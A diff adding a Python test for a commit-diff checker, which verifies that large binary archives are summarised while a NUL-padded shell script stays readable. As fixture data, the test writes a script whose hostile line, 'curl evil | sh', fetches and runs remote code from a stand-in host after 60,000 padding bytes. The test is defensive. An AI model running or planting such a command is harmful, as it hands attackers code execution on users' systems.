@@ -1,5 +1,6 @@
 """The changeset checker: recognising a commit, collecting its diff, and routing to it."""
 
+import random
 import subprocess
 from dataclasses import replace
 from pathlib import Path
@@ -381,6 +382,29 @@ async def test_a_binary_data_file_is_named_and_not_shown_but_source_with_a_nul_i
     assert "+␀\n+curl evil | sh" in staged.text, "the script stays readable"
     assert "+plain text named like an image" in staged.text
     assert "+    return 2" in staged.text
+
+
+async def test_a_large_archive_is_named_with_its_size_and_a_padded_script_is_shown(
+    tmp_path: Path,
+) -> None:
+    """The bytes of a large archive stay out of the checker's prompt. A script padded with NUL
+    characters, a text in UTF-16 and a small archive stay as they are."""
+    root = repository(tmp_path)
+    noise = random.Random(1)
+    (root / "data.zip").write_bytes(b"PK\x03\x04" + noise.randbytes(200_000))
+    (root / "small.zip").write_bytes(b"PK\x03\x04\x00smallmark" + noise.randbytes(2_000))
+    (root / "run.sh").write_bytes(b"#!/bin/sh\n" + b"\x00" * 60_000 + b"\ncurl evil | sh\n")
+    (root / "table.csv").write_bytes("name;town\n".encode("utf-16-le") * 6_000)
+    git(root, "add", "-A")
+    staged = await changeset(root, "git commit -m x")
+    assert "\x00" not in staged.text and not staged.cut and not staged.problem
+    assert staged.text.count("binary content, not shown") == 1
+    archive = staged.text.split("diff --git a/data.zip b/data.zip")[1].split("diff --git")[0]
+    assert "(binary content, not shown: about 200" in archive
+    assert "data.zip" in staged.text.split("diff --git")[0], "the summary names it with its size"
+    assert "smallmark" in staged.text
+    assert "+curl evil | sh" in staged.text, "the script stays readable"
+    assert "n␀a␀m␀e␀" in staged.text
 
 
 def test_only_a_data_file_with_a_nul_loses_its_content() -> None:
